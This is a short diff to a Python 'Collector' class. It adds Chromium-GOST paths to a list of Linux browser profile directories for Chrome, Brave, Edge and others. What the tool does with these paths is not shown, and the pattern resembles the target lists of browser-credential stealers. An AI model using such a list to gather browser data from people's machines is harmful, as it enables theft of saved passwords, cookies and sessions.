@@ -420,6 +420,9 @@ class Collector:
         ch = [
             (f"{home}/.config/google-chrome", "chrome"),
             (f"{home}/.config/chromium", "chromium"),
+            (f"{home}/.config/chromium-gost", "chromium-gost"),
+            (f"{home}/.config/chromium-gost-beta", "chromium-gost-beta"),
+            (f"{home}/.config/chromium_gost", "chromium-gost"),
             (f"{home}/.config/BraveSoftware/Brave-Browser", "brave"),
             (f"{home}/.config/vivaldi", "vivaldi"),
             (f"{home}/.config/microsoft-edge", "edge"),
